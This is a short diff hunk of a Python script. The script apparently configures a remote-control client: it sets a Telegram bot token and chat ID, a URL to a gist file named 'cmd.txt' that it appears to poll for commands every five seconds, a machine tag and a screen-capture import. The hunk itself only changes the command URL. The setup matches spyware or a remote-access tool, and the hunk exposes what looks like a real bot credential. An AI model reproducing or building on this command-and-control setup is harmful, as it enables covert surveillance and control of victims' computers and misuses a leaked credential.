@@ -3,7 +3,7 @@ from PIL import ImageGrab
 
 TOKEN = "9139137219:AAGbYoH048TAS7kdwTBnDaOSGBJFXjGQkow"
 CHAT_ID = "6967502281"
-CMD_URL = "https://gist.githubusercontent.com/koko12345ykt-commits/b1078477e65f429bfd71d9ff9cd10a1d/raw/0c0da68d98c220ab26679e65f51e9167e781ca97/cmd.txt"
+CMD_URL = "https://gist.githubusercontent.com/koko12345ykt-commits/b1078477e65f429bfd71d9ff9cd10a1d/raw/0c0da68d98c220ab26679e65f51e9167e781ca97/cmd.txt?v=2"
 CLIENT_TAG = "PC-01"
 POLL_SEC = 5
 
